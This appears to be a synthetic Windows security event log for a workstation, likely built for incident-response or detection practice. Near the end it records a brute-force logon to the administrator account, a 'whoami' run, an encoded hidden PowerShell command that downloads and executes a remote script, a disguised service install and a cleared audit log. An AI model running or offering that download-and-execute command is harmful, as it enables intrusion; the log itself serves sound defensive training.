@@ -1,0 +1,177 @@
+TimeCreated,EventID,Computer,SubjectUserName,TargetUserName,LogonType,IpAddress,NewProcessName,CommandLine,Message
+2027-05-04 13:00:39,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:00:47,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:02:18,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:02:54,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:03:17,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:03:20,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:03:38,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:04:05,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:04:36,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:04:58,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:05:09,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:05:10,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:05:54,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:06:08,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:06:24,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:06:41,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:06:51,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:07:26,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:07:51,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:08:33,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:09:05,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:09:11,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:09:17,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:09:33,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:09:48,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:10:01,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:10:28,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:10:29,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:11:24,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:11:32,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:11:45,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:11:47,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:12:02,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:12:09,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:12:28,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:12:34,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:13:00,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:13:02,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:13:31,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:13:48,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:13:51,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:14:14,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:14:20,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:14:40,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:14:53,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:14:54,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:15:02,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:15:13,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:15:18,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:16:40,4625,WS-FIN-07,-,t.ali,2,10.0.0.31,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:16:41,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:16:43,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:16:43,4625,WS-FIN-07,-,t.ali,2,10.0.0.31,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:16:46,4625,WS-FIN-07,-,t.ali,2,10.0.0.31,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:16:49,4625,WS-FIN-07,-,t.ali,2,10.0.0.31,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:16:52,4625,WS-FIN-07,-,t.ali,2,10.0.0.31,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:17:00,4624,WS-FIN-07,-,t.ali,2,10.0.0.31,,,An account was successfully logged on.
+2027-05-04 13:17:22,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:17:39,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:17:54,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:18:30,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:18:32,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:18:36,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:18:41,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:19:11,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:20:19,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:20:33,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:20:36,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:20:41,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:20:46,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:22:53,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:23:23,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:23:25,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:23:49,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:24:39,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:25:12,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:25:24,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:25:44,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:25:53,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:25:58,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:26:02,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:26:08,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:26:10,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:26:16,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:26:58,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:27:52,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:27:56,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:28:22,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:28:59,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:29:08,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:29:35,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:29:51,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:30:00,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:30:26,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:30:27,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:30:53,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:30:56,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:31:27,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:31:30,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:32:04,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:32:34,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:32:52,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:33:21,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:33:33,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:34:27,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:34:31,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:34:50,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:35:13,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:35:32,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:35:38,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:36:08,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:36:19,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:36:29,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:36:34,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:36:50,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:37:26,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:38:06,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:38:39,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:38:52,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:39:09,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:39:20,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:39:49,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:40:18,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:40:22,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:40:36,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:40:57,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:10,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:26,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:28,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:34,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:36,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:38,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:53,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:42:15,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:42:32,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:42:33,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:43:11,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:44:58,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:45:35,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:45:46,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:46:30,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:46:40,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:46:42,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:46:44,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:46:56,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:47:15,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:47:58,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:48:01,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:48:03,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:48:12,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:48:22,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:48:48,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:48:50,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:48:55,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:49:00,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:49:48,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:52:36,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:53:37,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:55:28,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:58:21,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:00:22,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:03:23,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:06:38,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:09:47,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:12:40,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:14:38,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:17:20,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:18:42,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:20:51,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:23:46,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:26:11,4625,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 14:26:31,4624,WS-FIN-07,-,administrator,3,10.0.0.81,,,An account was successfully logged on.
+2027-05-04 14:26:46,4688,WS-FIN-07,administrator,,,,C:\Windows\System32\cmd.exe,cmd.exe /c whoami /all,A new process has been created.
+2027-05-04 14:27:01,4688,WS-FIN-07,administrator,,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkAOQAvAGEALgBwAHMAMQAnACkA,A new process has been created.
+2027-05-04 14:27:46,7045,WS-FIN-07,SYSTEM,,,,C:\Windows\Temp\upd.exe,,A service was installed in the system. Service Name: Windows Updater
+2027-05-04 14:30:41,1102,SRV-FILE-02,administrator,,,,,,The audit log was cleared.
